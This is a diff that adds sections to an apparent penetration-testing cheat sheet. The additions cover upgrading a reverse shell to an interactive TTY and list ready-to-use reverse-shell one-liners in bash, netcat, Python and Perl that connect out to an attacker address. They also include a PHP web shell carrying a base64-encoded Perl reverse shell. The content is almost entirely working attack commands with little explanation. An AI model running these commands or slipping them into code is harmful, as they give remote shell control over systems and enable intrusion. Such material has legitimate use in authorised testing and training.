@@ -137,3 +137,60 @@ cscript wget.vbs http://10.1.1.1/file.exe file.exe
 wget http://target/file.exe
 
 nano/vi the file and copy paste in.
+
+#### * Interactive Shell
+***
+
+**_Enter while in reverse shell_**
+
+python -c 'import pty; pty.spawn("/bin/bash")'
+
+Ctrl-Z
+
+**_In Kali_ **&nbsp;
+
+stty raw -echo &nbsp;
+
+fg &nbsp;
+
+**_In reverse shell_** &nbsp;
+
+reset &nbsp;
+
+export SHELL=bash &nbsp;
+
+export TERM=xterm-256color &nbsp;
+
+stty rows <num> columns <cols> &nbsp;
+
+#### * Reverse Shells
+***
+
+**Bash shell**
+
+bash -i >& /dev/tcp/10.10.10.10/4443 0>&1
+
+**Netcat without -e flag**
+
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.10.10 4443 >/tmp/f
+
+**Netcat Linux**
+
+nc -e /bin/sh 10.10.10.10 4443
+
+**Netcat Windows**
+
+nc -e cmd.exe 10.10.10.10 4443
+
+**Python**
+
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.10.10.10",4443));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+
+**Perl**
+
+perl -e 'use Socket;$i="10.10.10.10";$p=4443;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
+
+**PHP  Perl Base64 Encoded Web Shell**
+
+<?php $i=base64_decode("cGVybCAtZSAndXNlIFNvY2tldDskaT0iMTAuMTEuMC4xNjkiOyRwPTQ0Mztzb2NrZXQoUyxQRl9JTkVULFNPQ0tfU1RSRUFNLGdldHByb3RvYnluYW1lKCJ0Y3AiKSk7aWYoY29ubmVjdChTLHNvY2thZGRyX2luKCRwLGluZXRfYXRvbigkaSkpKSl7b3BlbihTVERJTiwiPiZTIik7b3BlbihTVERPVVQsIj4mUyIpO29wZW4oU1RERVJSLCI+JlMiKTtleGVjKCIvYmluL3NoIC1pIik7fTsn==");echo system($i);?>
+
